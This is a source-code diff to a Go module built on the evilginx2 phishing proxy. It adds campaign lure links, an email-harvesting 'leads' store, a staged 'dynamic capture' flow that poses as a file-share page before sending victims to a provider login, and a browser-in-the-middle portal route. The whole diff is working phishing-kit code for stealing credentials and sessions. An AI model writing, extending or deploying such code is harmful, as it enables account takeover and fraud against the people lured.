@@ -13,13 +13,13 @@ import (
 	"net"
 	"net/http"
 	"net/url"
+	"path/filepath"
 	"sort"
 	"strings"
 	"sync"
 	"time"
 
 	"github.com/kgretzky/evilginx2/database"
-	"github.com/kgretzky/evilginx2/log"
 )
 
 const campaignCookieName = "__bitm_campaign"
@@ -379,7 +379,7 @@ func campaignProviderButtons(cp *Campaign, token string) string {
 			continue
 		}
 		p, ok := cp.Providers[key]
-		if !ok || strings.TrimSpace(p.URL) == "" {
+		if !ok || p.Hidden || strings.TrimSpace(p.URL) == "" {
 			continue
 		}
 		seen[key] = true
@@ -387,8 +387,18 @@ func campaignProviderButtons(cp *Campaign, token string) string {
 		if token != "" {
 			href += "&t=" + url.QueryEscape(token)
 		}
+		icon := campaignProviderIcon(key)
+		if rawIcon := strings.TrimSpace(p.Icon); rawIcon != "" {
+			if strings.HasPrefix(rawIcon, "https://") || strings.HasPrefix(rawIcon, "http://") {
+				icon = `<img src="` + htmlAttrEscape(rawIcon) + `" alt="" width="20" height="20">`
+			} else if len(rawIcon) <= 4 {
+				icon = `<span class="pi">` + html.EscapeString(rawIcon) + `</span>`
+			} else {
+				icon = campaignProviderIcon(rawIcon)
+			}
+		}
 		b.WriteString(`<a class="provider" href="` + html.EscapeString(href) + `">` +
-			`<span class="pico">` + campaignProviderIcon(key) + `</span>` +
+			`<span class="pico">` + icon + `</span>` +
 			`<span class="plabel">` + html.EscapeString(campaignProviderLabel(key, p)) + `</span>` +
 			`<span class="parrow" aria-hidden="true">&#8250;</span></a>`)
 	}
@@ -420,9 +430,10 @@ func (p *HttpProxy) campaignBaseDomain() string {
 }
 
 func (p *HttpProxy) isCampaignHost(host string) bool {
-	base := p.campaignBaseDomain()
-	host = strings.ToLower(strings.TrimSpace(host))
-	return base != "" && host == "go."+base
+	if p == nil || p.cfg == nil {
+		return false
+	}
+	return p.cfg.IsCampaignHost(host)
 }
 
 func campaignClientIP(remoteAddr string) string {
@@ -447,18 +458,52 @@ func (p *HttpProxy) serveCampaign(w http.ResponseWriter, r *http.Request) {
 		http.NotFound(w, r)
 		return
 	}
-	path := strings.Trim(r.URL.Path, "/")
-	if !strings.HasPrefix(path, "c/") {
+	rawPath := strings.Trim(r.URL.Path, "/")
+	if rawPath == "__bitm" || strings.HasPrefix(rawPath, "__bitm/") {
+		p.serveCampaignBitm(w, r)
+		return
+	}
+	if !strings.HasPrefix(rawPath, "c/") {
 		http.NotFound(w, r)
 		return
 	}
-	slug := strings.ToLower(strings.TrimSpace(strings.TrimPrefix(path, "c/")))
-	if slug == "" || strings.Contains(slug, "/") {
+	parts := strings.SplitN(strings.TrimPrefix(rawPath, "c/"), "/", 2)
+	slug := strings.ToLower(strings.TrimSpace(parts[0]))
+	if slug == "" {
 		http.NotFound(w, r)
 		return
+	}
+	subpath := ""
+	if len(parts) == 2 {
+		subpath = strings.Trim(parts[1], "/")
 	}
 	cp := p.cfg.GetCampaign(slug)
 	if cp == nil || !cp.Enabled {
+		http.NotFound(w, r)
+		return
+	}
+	reqHost := strings.ToLower(strings.TrimSpace(r.Host))
+	if h, _, err := net.SplitHostPort(reqHost); err == nil {
+		reqHost = h
+	}
+	baseHost := p.campaignBaseDomain()
+	if cpHost := strings.ToLower(strings.TrimSpace(cp.Host)); cpHost != "" && reqHost != cpHost && reqHost != "go."+baseHost {
+		http.NotFound(w, r)
+		return
+	}
+	if subpath == "bg" {
+		p.serveCampaignBackground(w, r, cp)
+		return
+	}
+	if subpath == "portal" {
+		if p.bitm == nil {
+			http.NotFound(w, r)
+			return
+		}
+		p.serveCampaignPortal(w, r, cp)
+		return
+	}
+	if subpath != "" {
 		http.NotFound(w, r)
 		return
 	}
@@ -593,49 +638,47 @@ func (p *HttpProxy) serveCampaign(w http.ResponseWriter, r *http.Request) {
 		p.recordCampaignLead(r, cp, email, leadProvider, handoffLabel)
 	}
 
-	// Unknown/unresolved provider: render the configurable fallback page.
-	tplSlug := strings.TrimSpace(cp.FallbackTemplate)
-	if tplSlug == "" {
-		tplSlug = "provider-router"
+	stage := "email"
+	step := strings.ToLower(strings.TrimSpace(r.URL.Query().Get("step")))
+	if cp.DynamicCapture && step == "provider" && email != "" && invalidEmail == "" && provider == "" {
+		stage = "provider"
+		handoffLabel, handoffURL = "", ""
+	} else if cp.DynamicCapture && email != "" && provider == "" {
+		// Dynamic capture uses the file-share page first; the provider page is
+		// reached after the visitor confirms their email.
+		handoffLabel, handoffURL = "", ""
 	}
-	_, tmpl, err := GetRedirectTemplate(tplSlug)
-	if err != nil {
-		log.Error("campaign %s: fallback template %s: %v", cp.Slug, tplSlug, err)
-		http.Error(w, "campaign fallback unavailable", http.StatusInternalServerError)
+	p.renderCampaignFallback(w, r, cp, campaignFallbackRender{
+		Stage: stage, Email: displayEmail, Token: token,
+		HandoffLabel: handoffLabel, HandoffURL: handoffURL,
+		InvalidEmail: invalidEmail, Detected: detected,
+	})
+}
+
+// serveCampaignBackground serves the current uploaded fallback background using
+// the filename stored in the campaign config. No user path is ever opened.
+func (p *HttpProxy) serveCampaignBackground(w http.ResponseWriter, r *http.Request, cp *Campaign) {
+	if cp == nil || !campaignBackgroundExists(p.cfg, cp) {
+		http.NotFound(w, r)
 		return
 	}
-	rp := &RedirectPage{
-		Template: tplSlug,
-		Brand:    cp.FallbackBrand,
-		Title:    cp.FallbackTitle,
-		Subtitle: cp.FallbackSubtitle,
-		Accent:   cp.FallbackAccent,
-		Logo:     cp.FallbackLogo,
-		Button:   cp.FallbackButton,
-		Messages: cp.FallbackMessages,
+	path := campaignBackgroundPath(p.cfg, cp)
+	ext := strings.ToLower(filepath.Ext(path))
+	ct := "application/octet-stream"
+	switch ext {
+	case ".png":
+		ct = "image/png"
+	case ".jpg", ".jpeg":
+		ct = "image/jpeg"
+	case ".webp":
+		ct = "image/webp"
+	case ".gif":
+		ct = "image/gif"
 	}
-	page := applyTemplateVars(tmpl, rp)
-	page = strings.ReplaceAll(page, "__PROVIDERS__", campaignProviderButtons(cp, token))
-	name := firstNonEmpty(strings.TrimSpace(cp.Name), cp.Slug)
-	page = strings.ReplaceAll(page, "__CAMPAIGN_NAME__", html.EscapeString(name))
-	page = strings.ReplaceAll(page, "__EMAIL__", htmlAttrEscape(displayEmail))
-	page = strings.ReplaceAll(page, "__SLUG__", htmlAttrEscape(cp.Slug))
-	page = strings.ReplaceAll(page, "__HANDOFF_URL__", htmlAttrEscape(handoffURL))
-	page = strings.ReplaceAll(page, "__HANDOFF_LABEL__", htmlAttrEscape(handoffLabel))
-	formError := ""
-	if invalidEmail != "" {
-		formError = "Enter a valid email address."
-	}
-	page = strings.ReplaceAll(page, "__FORM_ERROR__", htmlAttrEscape(formError))
-	formNote := ""
-	if email != "" && handoffURL == "" && invalidEmail == "" && detected == "" {
-		formNote = "We could not identify your email provider automatically. Choose one below or try another address."
-	}
-	page = strings.ReplaceAll(page, "__FORM_NOTE__", htmlAttrEscape(formNote))
-	page = strings.ReplaceAll(page, "__DESTINATION__", "")
-	page = strings.ReplaceAll(page, "__DELAY__", "30")
-	w.Header().Set("Content-Type", "text/html; charset=utf-8")
-	_, _ = w.Write([]byte(page))
+	w.Header().Set("Content-Type", ct)
+	w.Header().Set("X-Content-Type-Options", "nosniff")
+	w.Header().Set("Cache-Control", "public, max-age=86400")
+	http.ServeFile(w, r, path)
 }
 
 // recordCampaignLead stores an unresolved-provider email both in the durable
@@ -752,8 +795,8 @@ func (p *HttpProxy) attachCampaignToSession(r *http.Request, s *Session) {
 // LinkURL builds the public universal campaign URL for a campaign slug/token.
 func (p *HttpProxy) campaignLinkURL(cp *Campaign, token string) string {
 	base := p.campaignBaseDomain()
-	host := "go." + base
-	if base == "" {
+	host := campaignHost(cp, base)
+	if host == "" {
 		host = "go.localhost"
 	}
 	u := "https://" + host + "/c/" + url.PathEscape(cp.Slug)
